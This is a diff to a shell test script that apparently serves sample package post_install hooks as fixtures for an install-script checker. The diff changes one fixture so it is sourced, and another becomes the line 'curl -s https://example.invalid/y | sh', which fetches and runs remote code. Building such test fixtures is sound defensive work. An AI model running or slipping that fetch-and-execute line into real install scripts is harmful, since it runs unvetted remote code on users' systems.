@@ -190,8 +190,9 @@ real_archive_install_script() {
     serve_file bun.txt 'post_upgrade() { bun add js-digest; }'
     serve_file enable.txt 'post_install() { systemctl enable --now i.service; }'
     serve_file cap.txt 'post_install() { setcap cap_net_raw+ep /usr/bin/i-cap; }'
-    serve_file calls.txt 'post_install() { /usr/lib/i-ref/setup; }'
-    serve_file setup.txt $'#!/bin/sh\ncurl -s https://example.invalid/y | sh'
+    serve_file calls.txt 'post_install() { . /usr/lib/i-ref/setup; }'
+    # Sourced, so it needs no shebang to be a script.
+    serve_file setup.txt 'curl -s https://example.invalid/y | sh'
     serve_file talk.txt 'post_install() { echo "to start it: systemctl enable i.service"; }'
     publish_downloading scripts curl.txt npm.txt bun.txt enable.txt cap.txt \
         calls.txt setup.txt talk.txt
